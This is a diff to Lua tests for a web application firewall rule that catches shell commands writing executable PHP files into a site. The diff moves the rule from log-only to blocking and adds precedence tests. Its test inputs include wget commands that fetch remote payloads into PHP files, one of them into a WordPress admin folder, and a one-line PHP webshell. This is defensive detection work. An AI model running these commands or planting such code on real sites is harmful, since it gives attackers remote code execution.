@@ -1,4 +1,4 @@
--- Tests for rule 331 (rule_shell_write_exec, WAF_RCE, logonly): a shell
+-- Tests for rule 331 (rule_shell_write_exec, WAF_RCE, block, autoblock held): a shell
 -- command in the args or body that writes an executable file into the site,
 -- or backdates one.
 --
@@ -58,7 +58,7 @@ local function fires(c, label, want)
   check(hit == true, label .. " — hit=true (got " .. tostring(hit) .. ")")
   check(reason == want, label .. " — reason=" .. want .. " (got " .. tostring(reason) .. ")")
   check(rid == 331, label .. " — rule 331 (got " .. tostring(rid) .. ")")
-  check(action == "logonly", label .. " — logonly (got " .. tostring(action) .. ")")
+  check(action == "block", label .. " — block (got " .. tostring(action) .. ")")
 end
 local function clean(c, label)
   local hit, reason = waf.check(c)
@@ -67,8 +67,8 @@ end
 
 local FETCH, REDIR, TOUCH = "WAF_RCE:SHELL_FETCH_TO_EXEC", "WAF_RCE:SHELL_REDIRECT_TO_EXEC", "WAF_RCE:SHELL_TOUCH_BACKDATE"
 
-check(waf.get_config().rule_shell_write_exec == "logonly", "331 ships logonly")
-set_only({ rule_shell_write_exec = "logonly" })
+check(waf.get_config().rule_shell_write_exec == "block", "331 ships block")
+set_only({ rule_shell_write_exec = "block" })
 
 -- ── The tophair terminal, as it posted ──────────────────────────────────────
 fires(term("wget -q https://kaye1337.pages.dev/stfu/m.jpg -O wp-admin/css/colors/midnight/colors.php"),
@@ -187,6 +187,21 @@ clean(req({ body = "content=" .. ue(string.rep('<p class="cat">Price > 5 <a href
 check(det.detect_shell_write_exec(nil) == nil, "nil")
 check(det.detect_shell_write_exec("") == nil, "empty")
 
+-- Held (HoldAutoblock), so late: the armed 332 (PHP code in the query) on the
+-- same request keeps the headline, and its ban.
+do
+  set_only({ rule_shell_write_exec = "block", rule_php_code_args = "block" })
+  local c = req({ args = "x=" .. ue("<?php system($_GET[1]); ?>"), body = "cmd=" .. ue("wget -O x.php https://x.example/a") })
+  local hit, reason, _, action, _, rid = waf.check(c)
+  check(hit == true and action == "block" and rid == 332,
+        "armed 332 on the same request owns the headline (got " .. tostring(rid) .. " " .. tostring(reason) .. ")")
+end
+
+set_only({ rule_shell_write_exec = "logonly" })
+do
+  local hit, _, _, action, _, rid = waf.check(term("wget -O x.php https://x.example/a"))
+  check(hit == true and rid == 331 and action == "logonly", "331 at logonly logs only")
+end
 set_only({ rule_shell_write_exec = "disabled" })
 clean(term("wget -O x.php https://x.example/a"), "331 disabled")
 
